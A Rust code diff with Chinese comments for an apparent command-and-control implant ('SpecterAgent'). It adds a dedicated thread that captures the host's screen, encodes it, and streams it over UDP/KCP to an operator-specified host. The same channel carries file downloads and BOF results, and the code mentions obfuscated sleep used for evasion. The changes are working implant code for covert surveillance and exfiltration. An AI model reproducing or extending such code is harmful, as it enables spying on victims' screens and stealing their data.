@@ -60,6 +60,25 @@ const ENCODER_BUSY_POLL_INTERVAL: Duration = Duration::from_millis(2);
 /// 2590 启动载荷中可选目标帧率字段之前的固定头长度（action + port + host_len）。
 const SCREEN_START_HEADER_LEN: usize = 4;
 
+/// 2590 启动载荷分辨率档位编码：原画（不缩放）。
+const SCREEN_RESOLUTION_CODE_NATIVE: u8 = 0;
+
+/// 2590 启动载荷分辨率档位编码：1080p 上限。
+const SCREEN_RESOLUTION_CODE_1080P: u8 = 1;
+
+/// 2590 启动载荷分辨率档位编码：720p 上限。
+const SCREEN_RESOLUTION_CODE_720P: u8 = 2;
+
+/// 1080p 分辨率档位对应的最大输出高度，单位像素。
+const SCREEN_MAX_HEIGHT_1080P: u32 = 1080;
+
+/// 720p 分辨率档位对应的最大输出高度，单位像素。
+const SCREEN_MAX_HEIGHT_720P: u32 = 720;
+
+/// 独立屏幕推流线程名，便于调试器与日志辨认。
+#[cfg(windows)]
+const SCREEN_WORKER_THREAD_NAME: &str = "specter-screen";
+
 /// 目标帧率下限，单位 fps。
 ///
 /// 1 fps 是「几乎静止也保持一张活帧」的最低值，低于它不如直接停流。
@@ -159,7 +178,7 @@ fn parse_screen_action(payload: &[u8]) -> ScreenAction {
 
 /// 从 2590 启动载荷尾部解析可选的目标帧率（1..=120 fps）。
 ///
-/// 布局：`[0]=1 [1..3]=port_be [3]=host_len [4..4+host_len]=host_utf8 [4+host_len]=target_fps`。
+/// 布局：`[0]=1 [1..3]=port_be [3]=host_len [4..4+host_len]=host_utf8 [4+host_len]=target_fps [4+host_len+1]=res_code`。
 /// 老版本 master 不带该字节，返回 `None` 后沿用环境变量或默认 60 fps。
 fn parse_screen_target_fps(payload: &[u8]) -> Option<u32> {
     if payload.first().copied() != Some(SCREEN_ACTION_START) {
@@ -172,6 +191,27 @@ fn parse_screen_target_fps(payload: &[u8]) -> Option<u32> {
     let fps_offset = SCREEN_START_HEADER_LEN.checked_add(host_len)?;
     let raw = u32::from(*payload.get(fps_offset)?);
     (STREAM_TARGET_FPS_MIN..=STREAM_TARGET_FPS_MAX).contains(&raw).then_some(raw)
+}
+
+/// 从 2590 启动载荷尾部解析可选的最大输出高度档位。
+///
+/// 返回 `Some(None)` 表示显式切回原画，`Some(Some(1080))` / `Some(Some(720))` 表示
+/// 压低到对应高度，`None` 表示载荷未携带该字段（沿用当前值或默认原画）。
+fn parse_screen_max_height(payload: &[u8]) -> Option<Option<u32>> {
+    if payload.first().copied() != Some(SCREEN_ACTION_START) {
+        return None;
+    }
+    if payload.len() <= SCREEN_START_HEADER_LEN {
+        return None;
+    }
+    let host_len = usize::from(payload[3]);
+    let res_offset = SCREEN_START_HEADER_LEN.checked_add(host_len)?.checked_add(1)?;
+    match *payload.get(res_offset)? {
+        SCREEN_RESOLUTION_CODE_NATIVE => Some(None),
+        SCREEN_RESOLUTION_CODE_1080P => Some(Some(SCREEN_MAX_HEIGHT_1080P)),
+        SCREEN_RESOLUTION_CODE_720P => Some(Some(SCREEN_MAX_HEIGHT_720P)),
+        _ => None,
+    }
 }
 
 /// 推流开始时请求 1 ms 系统定时器粒度。
@@ -203,10 +243,513 @@ fn disable_high_resolution_timer() {
 }
 
 #[cfg(windows)]
+use std::sync::{
+    Arc, Mutex,
+    atomic::{AtomicBool, Ordering},
+    mpsc as std_mpsc,
+};
+
+#[cfg(windows)]
+use red_cell_common::transport::kcp::KcpSession;
+
+#[cfg(windows)]
+use crate::bof_transport::SendOutcome;
+#[cfg(windows)]
 use crate::screen::ScreenStreamer;
+
+/// 发送给独立屏幕推流线程的控制指令。
+#[cfg(windows)]
+enum ScreenWorkerCommand {
+    /// 运行中热切换目标帧率（1..=120 fps）。
+    SetFps(u32),
+    /// 运行中热切换最大输出高度（`None`=原画，`Some(1080)`/`Some(720)`）。
+    SetMaxHeight(Option<u32>),
+    /// 主循环刚向共享 KCP 会话写入了回调包，立刻唤醒线程把 UDP 数据报冲刷出去。
+    FlushKcp,
+    /// 优雅停止推流并释放 DXGI/MF 与 UDP 套接字。
+    Stop,
+}
+
+/// 独立屏幕推流线程的生命周期句柄。
+///
+/// 主循环通过本句柄控制推流参数、共享 KCP 会话并在停流或退出时回收线程，
+/// 全程不把 DXGI/MF 对象暴露到主线程。
+#[cfg(windows)]
+pub(super) struct ScreenWorkerHandle {
+    /// 向推流线程下发控制与 KCP 冲刷指令的通道。
+    cmd_tx: std_mpsc::Sender<ScreenWorkerCommand>,
+    /// 与推流线程共享的 KCP 会话（供 BOF 与文件下载通道零拷贝复用）。
+    kcp: Option<Arc<Mutex<KcpSession>>>,
+    /// 推流线程存活标记；线程退出（正常或连续失败）时自动清零。
+    alive: Arc<AtomicBool>,
+    /// 最近一次下发给线程的目标帧率，用于重复命令去重。
+    target_fps: u32,
+    /// 最近一次下发给线程的最大输出高度，用于重复命令去重。
+    max_output_height: Option<u32>,
+    /// 操作系统线程句柄；停流或 `Drop` 时 join 回收，避免 COM 资源悬挂。
+    join: Option<std::thread::JoinHandle<()>>,
+}
+
+#[cfg(windows)]
+impl std::fmt::Debug for ScreenWorkerHandle {
+    fn fmt(&self, formatter: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        formatter
+            .debug_struct("ScreenWorkerHandle")
+            .field("alive", &self.is_alive())
+            .field("target_fps", &self.target_fps)
+            .field("max_output_height", &self.max_output_height)
+            .field("has_kcp", &self.kcp.is_some())
+            .finish_non_exhaustive()
+    }
+}
+
+#[cfg(windows)]
+impl ScreenWorkerHandle {
+    /// 独立推流线程是否仍在运行。
+    pub(super) fn is_alive(&self) -> bool {
+        self.alive.load(Ordering::Acquire)
+    }
+
+    /// 取共享 KCP 会话句柄，供 BOF 线程使用。
+    pub(super) fn kcp_session(&self) -> Option<Arc<Mutex<KcpSession>>> {
+        if !self.is_alive() {
+            return None;
+        }
+        self.kcp.as_ref().filter(|slot| slot.lock().is_ok()).map(Arc::clone)
+    }
+
+    /// 通过共享 KCP 会话发送一条回调消息，并立刻唤醒推流线程冲刷 UDP。
+    pub(super) fn send_kcp_channel(
+        &self,
+        channel: u32,
+        request_id: u32,
+        payload: &[u8],
+    ) -> SendOutcome {
+        if !self.is_alive() {
+            return SendOutcome::NoSession;
+        }
+        let Some(slot) = self.kcp.as_ref() else {
+            return SendOutcome::NoSession;
+        };
+        let outcome = crate::bof_transport::send_on_session_with_request_id(
+            slot,
+            channel,
+            Some(request_id),
+            payload,
+        );
+        if matches!(&outcome, SendOutcome::Accepted(_)) {
+            let _ = self.cmd_tx.send(ScreenWorkerCommand::FlushKcp);
+        }
+        outcome
+    }
+
+    /// 热切换推流线程的目标帧率。
+    fn set_target_fps(&mut self, fps: u32) {
+        if self.target_fps == fps {
+            return;
+        }
+        self.target_fps = fps;
+        let _ = self.cmd_tx.send(ScreenWorkerCommand::SetFps(fps));
+    }
+
+    /// 热切换推流线程的最大输出高度。
+    fn set_max_output_height(&mut self, max_height: Option<u32>) {
+        if self.max_output_height == max_height {
+            return;
+        }
+        self.max_output_height = max_height;
+        let _ = self.cmd_tx.send(ScreenWorkerCommand::SetMaxHeight(max_height));
+    }
+
+    /// 通知推流线程退出并同步等待其释放资源。
+    fn stop(mut self) {
+        self.shutdown_inner();
+    }
+
+    /// `stop` 与 `Drop` 共用的退出收尾逻辑。
+    fn shutdown_inner(&mut self) {
+        let _ = self.cmd_tx.send(ScreenWorkerCommand::Stop);
+        if let Some(handle) = self.join.take() {
+            let _ = handle.join();
+        }
+    }
+}
+
+#[cfg(windows)]
+impl Drop for ScreenWorkerHandle {
+    fn drop(&mut self) {
+        self.shutdown_inner();
+    }
+}
+
+/// 推流线程的 COM 多线程套间守卫：确保 DXGI/MF/WinRT 在专用线程上配对初始化与反初始化。
+#[cfg(windows)]
+struct ComThreadGuard {
+    /// 是否由本守卫成功初始化了 COM（仅 S_OK / S_FALSE 时需要在 Drop 配对 CoUninitialize）。
+    initialized: bool,
+}
+
+#[cfg(windows)]
+#[allow(unsafe_code)]
+impl ComThreadGuard {
+    fn enter() -> Self {
+        use windows::Win32::Foundation::{S_FALSE, S_OK};
+        use windows::Win32::System::Com::{COINIT_MULTITHREADED, CoInitializeEx};
+        // SAFETY: 在新建的独立线程入口初始化 MTA COM 套间，不传递外部指针。
+        let hr = unsafe { CoInitializeEx(None, COINIT_MULTITHREADED) };
+        Self { initialized: hr == S_OK || hr == S_FALSE }
+    }
+}
+
+#[cfg(windows)]
+#[allow(unsafe_code)]
+impl Drop for ComThreadGuard {
+    fn drop(&mut self) {
+        if self.initialized {
+            // SAFETY: 与 `ComThreadGuard::enter` 在同一线程上配对调用，且在所有 COM 对象销毁之后执行。
+            unsafe { windows::Win32::System::Com::CoUninitialize() };
+        }
+    }
+}
+
+/// 推流线程的高精度定时器 RAII 守卫，保证任何退出路径都会恢复系统默认粒度。
+#[cfg(windows)]
+struct HighResTimerGuard;
+
+#[cfg(windows)]
+impl HighResTimerGuard {
+    fn enter() -> Self {
+        enable_high_resolution_timer();
+        Self
+    }
+}
+
+#[cfg(windows)]
+impl Drop for HighResTimerGuard {
+    fn drop(&mut self) {
+        disable_high_resolution_timer();
+    }
+}
+
+/// 推流线程存活标记 RAII 守卫：无论正常退出还是 panic 都会将 `alive` 清零。
+#[cfg(windows)]
+struct AliveGuard(Arc<AtomicBool>);
+
+#[cfg(windows)]
+impl Drop for AliveGuard {
+    fn drop(&mut self) {
+        self.0.store(false, Ordering::Release);
+    }
+}
+
+/// 启动独立的屏幕推流 OS 线程，独占 DXGI/MF 采集编码与 UDP 收发循环。
+#[cfg(windows)]
+fn spawn_screen_worker(
+    request_id: u32,
+    initial_fps: u32,
+    initial_max_height: Option<u32>,
+    udp: super::screen_udp::ScreenUdpTransport,
+) -> std::io::Result<ScreenWorkerHandle> {
+    let kcp = udp.kcp_session();
+    let alive = Arc::new(AtomicBool::new(true));
+    let worker_alive = Arc::clone(&alive);
+    let (cmd_tx, cmd_rx) = std_mpsc::channel();
+
+    let join = std::thread::Builder::new().name(SCREEN_WORKER_THREAD_NAME.to_string()).spawn(
+        move || {
+            run_screen_worker_thread(
+                request_id,
+                initial_fps,
+                initial_max_height,
+                udp,
+                cmd_rx,
+                worker_alive,
+            );
+        },
+    )?;
+
+    Ok(ScreenWorkerHandle {
+        cmd_tx,
+        kcp,
+        alive,
+        target_fps: initial_fps,
+        max_output_height: initial_max_height,
+        join: Some(join),
+    })
+}
+
+/// 独立推流线程主循环：脱离 HTTP 心跳与命令派发，恒定按目标帧率推流。
+#[cfg(windows)]
+fn run_screen_worker_thread(
+    request_id: u32,
+    mut current_fps: u32,
+    initial_max_height: Option<u32>,
+    mut udp: super::screen_udp::ScreenUdpTransport,
+    cmd_rx: std_mpsc::Receiver<ScreenWorkerCommand>,
+    alive: Arc<AtomicBool>,
+) {
+    // 声明顺序决定逆序 Drop：COM 守卫最先声明、最后释放，确保所有 DXGI/MF 对象先于 CoUninitialize 销毁。
+    let _com_guard = ComThreadGuard::enter();
+    let _alive_guard = AliveGuard(alive);
+    let _timer_guard = HighResTimerGuard::enter();
+
+    let mut streamer = match ScreenStreamer::new_with_options(current_fps, initial_max_height) {
+        Ok(streamer) => streamer,
+        Err(error) => {
+            warn!(request_id, %error, "屏幕流独立线程启动失败（采集器/编码器不可用）");
+            return;
+        }
+    };
+
+    let mut interval = frame_interval(current_fps);
+    let mut acquire_wait_ms = stream_acquire_wait_ms(interval);
+    streamer.set_target_interval(interval);
+
+    info!(
+        request_id,
+        width = streamer.width(),
+        height = streamer.height(),
+        target_fps = current_fps,
+        max_output_height = ?initial_max_height,
+        hardware = streamer.is_hardware(),
+        encoder = streamer.encoder_name(),
+        bitrate_bps = streamer.bitrate_bps(),
+        "屏幕流独立推流线程已启动（UDP）"
+    );
+
+    let mut error_streak: u32 = 0;
+    let mut next_tick = Instant::now();
+
+    'worker: loop {
+        // 每拍开始前先非阻塞排空控制指令，保证 Stop / 参数切换即时生效。
+        loop {
+            match cmd_rx.try_recv() {
+                Ok(ScreenWorkerCommand::Stop) | Err(std_mpsc::TryRecvError::Disconnected) => {
+                    break 'worker;
+                }
+                Ok(ScreenWorkerCommand::FlushKcp) => {
+                    udp.flush_kcp_now();
+                }
+                Ok(ScreenWorkerCommand::SetFps(new_fps)) => {
+                    if current_fps != new_fps {
+                        match streamer.set_target_fps(new_fps) {
+                            Ok(()) => {
+                                current_fps = new_fps;
+                                interval = frame_interval(current_fps);
+                                acquire_wait_ms = stream_acquire_wait_ms(interval);
+                                streamer.set_target_interval(interval);
+                                next_tick = Instant::now();
+                                info!(
+                                    request_id,
+                                    target_fps = current_fps,
+                                    "屏幕流独立线程已热切换目标帧率"
+                                );
+                            }
+                            Err(error) => {
+                                warn!(
+                                    request_id,
+                                    target_fps = new_fps,
+                                    %error,
+                                    "屏幕流独立线程热切换目标帧率失败"
+                                );
+                            }
+                        }
+                    }
+                }
+                Ok(ScreenWorkerCommand::SetMaxHeight(new_max_height)) => {
+                    if streamer.max_output_height() != new_max_height {
+                        match streamer.set_max_output_height(new_max_height) {
+                            Ok(()) => {
+                                info!(
+                                    request_id,
+                                    max_output_height = ?new_max_height,
+                                    width = streamer.width(),
+                                    height = streamer.height(),
+                                    "屏幕流独立线程已热切换分辨率档位"
+                                );
+                            }
+                            Err(error) => {
+                                warn!(
+                                    request_id,
+                                    max_output_height = ?new_max_height,
+                                    %error,
+                                    "屏幕流独立线程热切换分辨率档位失败"
+                                );
+                            }
+                        }
+                    }
+                }
+                Err(std_mpsc::TryRecvError::Empty) => break,
+            }
+        }
+
+        // 无条件推进 UDP 收发（NACK / 保活 / IDR / KCP）。
+        udp.pump();
+        let keyframe_requested = udp.take_keyframe_request();
+        let send_failures = Some(udp.send_failures());
+
+        streamer.note_transport_pressure(send_failures);
+        if keyframe_requested {
+            if streamer.force_keyframe() {
+                info!("收到对端关键帧请求，已通知编码器生成 IDR");
+            } else {
+                warn!("收到对端关键帧请求，但被编码器节流拦下，下一拍重试");
+            }
+        }
+
+        let pump_start = Instant::now();
+        let pump_result = streamer.pump(acquire_wait_ms);
+        streamer.record_pump_elapsed(pump_start.elapsed());
+
+        let emitted_any = match pump_result {
+            Ok(frames) => {
+                error_streak = 0;
+                let any = !frames.is_empty();
+                for frame in frames {
+                    let is_idr = frame.flags.is_keyframe();
+                    let encoder_hardware = frame.flags.is_hardware_encoder();
+                    let send_start = Instant::now();
+                    if !udp.send_video_frame(&frame.payload, is_idr, encoder_hardware) {
+                        warn!(
+                            frame_seq = frame.frame_seq,
+                            bytes = frame.payload.len(),
+                            "屏幕 UDP 帧入队失败，丢弃该帧"
+                        );
+                    }
+                    streamer.record_send_elapsed(send_start.elapsed());
+                }
+                any
+            }
+            Err(error) => {
+                if !error.is_recoverable_capture_session() {
+                    error_streak = error_streak.saturating_add(1);
+                    if error_streak >= MAX_CONSECUTIVE_SCREEN_FAILURES {
+                        warn!(
+                            request_id,
+                            %error,
+                            failures = error_streak,
+                            "屏幕流独立线程连续失败，自动停止推流"
+                        );
+                        break 'worker;
+                    }
+                    warn!(%error, failures = error_streak, "屏幕流独立线程本拍失败，下一拍重试");
+                }
+                false
+            }
+        };
+
+        let after_pump = Instant::now();
+        let encoder_busy = !streamer.needs_input();
+        let sleep_for = if !emitted_any && encoder_busy {
+            next_tick = after_pump;
+            ENCODER_BUSY_POLL_INTERVAL
+        } else {
+            next_tick += interval;
+            if next_tick < after_pump {
+                next_tick = after_pump;
+            }
+            next_tick.saturating_duration_since(after_pump)
+        };
+
+        if !sleep_for.is_zero() {
+            let sleep_start = Instant::now();
+            let wake_at = sleep_start + sleep_for;
+            while let Some(remaining) = wake_at.checked_duration_since(Instant::now()) {
+                match cmd_rx.recv_timeout(remaining) {
+                    Ok(ScreenWorkerCommand::Stop)
+                    | Err(std_mpsc::RecvTimeoutError::Disconnected) => break 'worker,
+                    Ok(ScreenWorkerCommand::FlushKcp) => {
+                        // 立刻冲刷 KCP 后继续睡满本拍剩余时间，不打乱视频帧节拍。
+                        udp.flush_kcp_now();
+                    }
+                    Ok(ScreenWorkerCommand::SetFps(new_fps)) => {
+                        if current_fps != new_fps && streamer.set_target_fps(new_fps).is_ok() {
+                            current_fps = new_fps;
+                            interval = frame_interval(current_fps);
+                            acquire_wait_ms = stream_acquire_wait_ms(interval);
+                            streamer.set_target_interval(interval);
+                            next_tick = Instant::now();
+                            info!(
+                                request_id,
+                                target_fps = current_fps,
+                                "屏幕流独立线程已热切换目标帧率"
+                            );
+                        }
+                        break;
+                    }
+                    Ok(ScreenWorkerCommand::SetMaxHeight(new_max_height)) => {
+                        if streamer.max_output_height() != new_max_height
+                            && streamer.set_max_output_height(new_max_height).is_ok()
+                        {
+                            info!(
+                                request_id,
+                                max_output_height = ?new_max_height,
+                                width = streamer.width(),
+                                height = streamer.height(),
+                                "屏幕流独立线程已热切换分辨率档位"
+                            );
+                        }
+                        break;
+                    }
+                    Err(std_mpsc::RecvTimeoutError::Timeout) => break,
+                }
+            }
+            streamer.record_sleep_elapsed(sleep_start.elapsed());
+        }
+    }
+
+    let stats = udp.stats();
+    info!(
+        request_id,
+        datagrams_sent = stats.datagrams_sent,
+        datagrams_received = stats.datagrams_received,
+        datagrams_rejected = stats.datagrams_rejected,
+        frames_sent = stats.frames_sent,
+        frames_dropped = stats.frames_dropped,
+        fec_recoveries = stats.fec_recoveries,
+        nacks_sent = stats.nacks_sent,
+        retransmits_sent = stats.retransmits_sent,
+        idr_requests_received = stats.idr_requests_received,
+        send_failures = udp.send_failures(),
+        "屏幕流独立推流线程与 UDP 发端已停止"
+    );
+}
 
 #[cfg(windows)]
 impl SpecterAgent {
+    /// 获取当前可用的 KCP 会话句柄（独立推流线程优先，其次内联 UDP）。
+    pub(super) fn screen_kcp_session(&self) -> Option<Arc<Mutex<KcpSession>>> {
+        if let Some(worker) = self.screen_worker.as_ref()
+            && let Some(session) = worker.kcp_session()
+        {
+            return Some(session);
+        }
+        self.screen_udp.as_ref().and_then(|udp| udp.kcp_session())
+    }
+
+    /// 通过当前可用的屏幕 KCP 通道发送业务包（文件下载等）。
+    pub(super) fn send_screen_kcp_channel(
+        &mut self,
+        channel: u32,
+        request_id: u32,
+        payload: &[u8],
+    ) -> Option<SendOutcome> {
+        if let Some(worker) = self.screen_worker.as_ref().filter(|w| w.is_alive()) {
+            return Some(worker.send_kcp_channel(channel, request_id, payload));
+        }
+        self.screen_udp.as_mut().map(|udp| udp.send_kcp_channel(channel, request_id, payload))
+    }
+
+    /// 若独立推流线程已异常退出，及时回收句柄。
+    fn reap_dead_screen_worker(&mut self) {
+        if self.screen_worker.as_ref().is_some_and(|worker| !worker.is_alive()) {
+            if let Some(worker) = self.screen_worker.take() {
+                worker.stop();
+            }
+            self.screen_request_id = 0;
+        }
+    }
+
     /// 处理 2590 任务包；返回 `true` 表示该包已被本模块消费。
     ///
     /// 调用方必须在 `dispatch()` 之前调用：dispatch 不认识 2590，会回一个
@@ -236,51 +779,128 @@ impl SpecterAgent {
         self.screen_target_fps.unwrap_or_else(target_fps)
     }
 
-    /// 创建推流管道。若已在推流且收到新的目标帧率，则热切换编码器与节拍而不中断 UDP 会话。
+    /// 创建推流管道。
+    ///
+    /// 优先打开 UDP 并交给独立 OS 线程运行（彻底隔绝 HTTP 心跳与命令执行抖动）；
+    /// 若 UDP 不可用（例如 Legacy 会话或端口不可达），自动退回主循环内联 TCP 2590 回调。
+    /// 已在推流时收到新的帧率或分辨率档位，直接热切换而不中断 UDP 会话。
     fn start_screen_stream(&mut self, request_id: u32, payload: &[u8]) {
+        self.reap_dead_screen_worker();
+
         let requested_fps = parse_screen_target_fps(payload);
         if let Some(fps) = requested_fps {
             self.screen_target_fps = Some(fps);
         }
+        let requested_max_height = parse_screen_max_height(payload);
+        if let Some(max_height) = requested_max_height {
+            self.screen_max_height = max_height;
+        }
+
+        if let Some(worker) = self.screen_worker.as_mut() {
+            let mut updated = false;
+            if let Some(fps) = requested_fps
+                && worker.target_fps != fps
+            {
+                worker.set_target_fps(fps);
+                updated = true;
+            }
+            if let Some(max_height) = requested_max_height
+                && worker.max_output_height != max_height
+            {
+                worker.set_max_output_height(max_height);
+                updated = true;
+            }
+            if !updated {
+                info!(request_id, "屏幕流独立线程已在运行，忽略重复启动");
+            }
+            return;
+        }
 
         if let Some(streamer) = self.screen_stream.as_mut() {
+            let mut updated = false;
             if let Some(fps) = requested_fps
                 && streamer.target_fps() != fps
             {
                 match streamer.set_target_fps(fps) {
                     Ok(()) => {
                         info!(request_id, target_fps = fps, "屏幕流运行中已切换目标帧率");
+                        updated = true;
                     }
                     Err(error) => {
                         warn!(request_id, target_fps = fps, %error, "屏幕流热切换目标帧率失败");
                     }
                 }
-            } else {
+            }
+            if let Some(max_height) = requested_max_height
+                && streamer.max_output_height() != max_height
+            {
+                match streamer.set_max_output_height(max_height) {
+                    Ok(()) => {
+                        info!(
+                            request_id,
+                            max_output_height = ?max_height,
+                            "屏幕流运行中已切换分辨率档位"
+                        );
+                        updated = true;
+                    }
+                    Err(error) => {
+                        warn!(
+                            request_id,
+                            max_output_height = ?max_height,
+                            %error,
+                            "屏幕流热切换分辨率档位失败"
+                        );
+                    }
+                }
+            }
+            if !updated {
                 info!(request_id, "屏幕流已在运行，忽略重复启动");
             }
             return;
         }
 
         let fps = self.effective_screen_target_fps();
-        match ScreenStreamer::new_with_fps(fps) {
+        let max_height = self.screen_max_height;
+
+        // 优先尝试建立 UDP 并交给独立 OS 线程：不受主循环 HTTP checkin / shell / download 阻塞。
+        if let Some(udp) = self.try_open_screen_udp(payload) {
+            match spawn_screen_worker(request_id, fps, max_height, udp) {
+                Ok(worker) => {
+                    self.screen_worker = Some(worker);
+                    self.screen_request_id = request_id;
+                    self.screen_error_streak = 0;
+                    return;
+                }
+                Err(error) => {
+                    warn!(
+                        request_id,
+                        %error,
+                        "创建屏幕流独立线程失败，回退主循环内联推流"
+                    );
+                }
+            }
+        }
+
+        match ScreenStreamer::new_with_options(fps, max_height) {
             Ok(streamer) => {
                 info!(
                     request_id,
                     width = streamer.width(),
                     height = streamer.height(),
                     target_fps = fps,
+                    max_output_height = ?max_height,
                     hardware = streamer.is_hardware(),
                     encoder = streamer.encoder_name(),
                     bitrate_bps = streamer.bitrate_bps(),
-                    "屏幕流已启动"
+                    "屏幕流已启动（内联回退模式）"
                 );
                 self.screen_stream = Some(streamer);
                 self.screen_request_id = request_id;
                 self.screen_error_streak = 0;
                 // 只在真正开始推流后提升定时器精度，空闲轮询保持系统默认。
                 enable_high_resolution_timer();
-                // UDP 只是加速通道：建链失败会退回 2590 回调，不影响推流可用性。
-                self.open_screen_udp(payload);
+                // 再次尝试打开内联 UDP（若上面只是 spawn 失败仍可走 UDP）。
+                self.screen_udp = self.try_open_screen_udp(payload);
             }
             Err(error) => {
                 warn!(request_id, %error, "屏幕流启动失败（采集器/编码器不可用）");
@@ -297,27 +917,31 @@ impl SpecterAgent {
     /// 载荷格式见 `docs/SCREEN-STREAM-PROTOCOL.md` §10：动作字节之后是
     /// 端口（大端 2 字节）与可选主机名。解析失败按「没给端点」处理，
     /// 让配置值与回调 URL 主机名接管。
-    fn open_screen_udp(&mut self, payload: &[u8]) {
+    fn try_open_screen_udp(&self, payload: &[u8]) -> Option<super::screen_udp::ScreenUdpTransport> {
         let session_key = match self.ecdh_session.as_ref() {
             Some(session) => session.session_key,
             None => {
                 info!("当前会话没有 ECDH 密钥，屏幕流继续走 TCP 回调");
-                return;
+                return None;
             }
         };
 
         // 端点解析失败不是错误：主机名/端口都还有配置与回调 URL 两层兜底。
         let endpoint = super::screen_udp::parse_screen_endpoint(payload).unwrap_or((None, 0));
-        self.screen_udp = super::screen_udp::ScreenUdpTransport::try_open(
+        super::screen_udp::ScreenUdpTransport::try_open(
             self.agent_id,
             &session_key,
             &self.config,
             endpoint,
-        );
+        )
     }
 
-    /// 丢弃推流管道。DXGI/MF 对象随 `drop` 释放，不需要额外清理步骤。
+    /// 丢弃推流管道或停止独立推流线程。DXGI/MF 对象随 `drop` 释放，不需要额外清理步骤。
     fn stop_screen_stream(&mut self) {
+        if let Some(worker) = self.screen_worker.take() {
+            worker.stop();
+            info!(request_id = self.screen_request_id, "屏幕流独立线程已停止");
+        }
         if self.screen_stream.take().is_some() {
             // 推流结束立刻恢复系统定时器精度，不影响 agent 的其他工作。
             disable_high_resolution_timer();
@@ -344,6 +968,7 @@ impl SpecterAgent {
         self.screen_request_id = 0;
         self.screen_error_streak = 0;
         self.screen_target_fps = None;
+        self.screen_max_height = None;
     }
 
     /// 推进一拍采集/编码，并把产出的帧全部发出去；返回本拍是否实际发出至少一帧。
@@ -493,6 +1118,13 @@ impl SpecterAgent {
     /// 超时），再把「本拍耗时」补足到一个帧间隔。处理已经超时就立刻进入
     /// 下一拍，不做任何固定睡眠，避免把编码延迟串行叠加到每一帧。
     pub(super) async fn sleep_with_stream(&mut self, delay_ms: u64, transport: ScreenTransport) {
+        self.reap_dead_screen_worker();
+        if self.screen_worker.is_some() {
+            // 独立推流线程运行期间严禁 Cronos 混淆睡眠（XOR `.rdata` 会打崩后台 DXGI/MF 线程），
+            // 直接普通异步睡眠，把主循环与推流节拍完全解耦。
+            tokio::time::sleep(Duration::from_millis(delay_ms)).await;
+            return;
+        }
         if self.screen_stream.is_none() {
             crate::sleep_obf::obfuscated_sleep(delay_ms, self.config.sleep_technique).await;
             return;
@@ -615,6 +1247,28 @@ mod tests {
         assert_eq!(parse_screen_target_fps(&[SCREEN_ACTION_START, 0x0A, 0x29, 0, 0]), None);
         assert_eq!(parse_screen_target_fps(&[SCREEN_ACTION_START, 0x0A, 0x29, 0, 200]), None);
         assert_eq!(parse_screen_target_fps(&[SCREEN_ACTION_STOP, 0, 0, 0, 60]), None);
+    }
+
+    #[test]
+    fn parses_optional_max_height_from_start_payload() {
+        // 不带分辨率字节时返回 None。
+        assert_eq!(parse_screen_max_height(&[SCREEN_ACTION_START, 0x0A, 0x29, 0, 60]), None);
+        // 0=原画、1=1080p、2=720p。
+        assert_eq!(
+            parse_screen_max_height(&[SCREEN_ACTION_START, 0x0A, 0x29, 0, 60, 0]),
+            Some(None)
+        );
+        assert_eq!(
+            parse_screen_max_height(&[SCREEN_ACTION_START, 0x0A, 0x29, 2, b'h', b'i', 60, 1]),
+            Some(Some(1080))
+        );
+        assert_eq!(
+            parse_screen_max_height(&[SCREEN_ACTION_START, 0x0A, 0x29, 0, 90, 2]),
+            Some(Some(720))
+        );
+        // 未知编码与停止载荷均忽略。
+        assert_eq!(parse_screen_max_height(&[SCREEN_ACTION_START, 0x0A, 0x29, 0, 60, 9]), None);
+        assert_eq!(parse_screen_max_height(&[SCREEN_ACTION_STOP, 0, 0, 0, 60, 1]), None);
     }
 
     #[test]
